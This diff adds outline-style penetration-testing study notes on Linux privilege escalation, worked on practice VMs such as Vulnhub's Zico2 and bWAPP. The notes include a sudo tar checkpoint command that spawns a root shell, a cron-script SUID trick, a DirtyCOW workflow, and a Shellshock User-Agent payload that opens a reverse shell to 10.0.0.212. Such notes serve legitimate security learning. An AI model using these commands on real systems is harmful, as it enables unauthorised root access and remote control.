@@ -181,3 +181,87 @@ Host-Based Vulnerabilities Pt.3
     -   Software and hardware
 -   Scheduled Tasks
 -   Kernel Exploits
+
+Host-Based Vulnerabilities Pt.4
+-------------------------------
+
+-   Privilege escalation
+    -   Linux-specific
+        -   SUID/SGID programs
+            -   Run commands/executables as other user
+            -   The `passwd` command is prime example
+            -   How to search for executables that run as another user
+                -   `ls -l`
+                -   `find / -perms -u=s -o -g=s -type f 2>/dev/null`
+                    -   DEMO: bWAPP old nmap
+        -   Sticky bits
+            -   Used to prevent file deletion by anyone except the owner or root
+            -   Set on `/tmp` and `/home` by default
+            -   Set sticky bit
+                -   `chmod +t /common_directory`
+        -   Unsecure SUDO
+            -   Takes advantage of poorly configured sudo
+                -   Allowing users to sudo as administrator or even root
+            -   EXAMPLE: ZICO2 from Vulnhub
+                -   Gain limited access as zico user
+                    -   SSH with Zico's stolen creds
+                -   `sudo -l` to list sudo rights
+                -   `man tar` for possible insight to shell command execution
+                    -   See `--checkpoint` and `--checkpoint-action=`
+                        -   See further: https://www.gnu.org/software/tar/manual/html_section/tar_26.html
+                -   Using this knowledge...
+                    -   `sudo -u root tar -cf /dev/null sploit --checkpoint=1 --checkpoint-action='exec=/bin/bash'`
+                        -   You now have root privileges
+
+Host-Based Vulnerabilities Pt.5
+-------------------------------
+
+-   Ret2libc
+    -   Properly "*Return-to-libc*"
+        -   Method of defeating stack protection in Linux
+    -   Allows for Buffer Overflow attack
+        -   Redirect code execution to libc library
+            -   Which then executes arbitrary code of your design
+    -   Learn more: https://tinyurl.com/yastt59d
+    -   Try it: https://vulnhub.com/entry/smashthetux-101,138/
+        -   Read walkthrough by Goblin
+-   Scheduled tasks
+    -   Check `/etc/crontab` for possible exploit
+    -   DEMO: bWAPP script2.sh
+        1.  `cat /etc/crontab`
+        2.  `ls -l /root/script2.sh`
+        -   Example of insecure file/folder permissions
+        1.  Modify script: `chmod u+s /bin/dash`
+        2.  Wait
+        3.  `/bin/dash`
+        4.  `whoami` and/or `id`
+-   Kernel exploits
+    -   Shellshock
+        -   DEMO: Vulnhub Pentesterlab Shellshock vm
+            -   Intercept with Burp
+                -   http://10.0.0.177/cgi-bin/status
+            -   Modify User Agent to...
+                -   () { ignored;};/bin/bash -i >& /dev/tcp/10.0.0.212/4444/ 0>&1
+            -   Check listener for connection
+        -   Learn more: https://www.owasp.org/images/1/1b/Shellshock_-_Tudor_Enache.pdf
+    -   DirtyCOW
+        -   Effective against Linux Kernel version below 3.9
+        -   Race condition exploit
+        -   Back to Zico
+            -   `uname -a`
+            -   `searchsploit Dirty COW`
+            -   Good hit! 40839.c
+            -   Copy that to Zico machine
+            -   Read instructions and compile accordingly
+            -   Execute and wait
+            -   Login with newly created user
+-   Unsecure service and protocol configurations
+
+-   Exploitable services
+
+-   Writable services
+    -   Modifying the startup parameters of a service
+        -   Executable path
+        -   Service account
+        -   Unquoted service paths
+            -   Diagram
